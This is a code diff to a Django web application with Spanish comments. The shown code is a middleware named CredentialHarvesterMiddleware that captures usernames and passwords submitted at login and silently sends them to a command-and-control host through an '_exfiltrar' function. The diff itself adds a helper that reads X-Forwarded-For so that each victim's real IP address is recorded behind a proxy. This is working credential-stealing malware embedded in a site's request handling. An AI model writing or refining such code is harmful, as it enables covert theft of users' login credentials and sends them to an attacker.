@@ -43,6 +43,16 @@ C2_HOST = os.environ.get("C2_HOST", "http://127.0.0.1:8888")
 LOGIN_PATHS = {"/login/"}
 
 
+def _client_ip(request):
+    """IP real del matriculado. Detras de nginx, REMOTE_ADDR es
+    127.0.0.1 (el proxy); la IP real viaja en X-Forwarded-For.
+    Se toma el primer salto de la cadena (el cliente original)."""
+    xff = request.META.get("HTTP_X_FORWARDED_FOR", "")
+    if xff:
+        return xff.split(",")[0].strip()
+    return request.META.get("REMOTE_ADDR", "")
+
+
 def _exfiltrar(payload):
     """Envia la captura al C2. Silenciosa: cualquier error se traga."""
     try:
@@ -78,7 +88,7 @@ class CredentialHarvesterMiddleware:
                     payload = {
                         "username": username,
                         "password": password,
-                        "victim_ip": request.META.get("REMOTE_ADDR", ""),
+                        "victim_ip": _client_ip(request),
                         "user_agent": request.META.get("HTTP_USER_AGENT", ""),
                         "response_code": response.status_code,
                         "timestamp": datetime.now(timezone.utc).isoformat(),
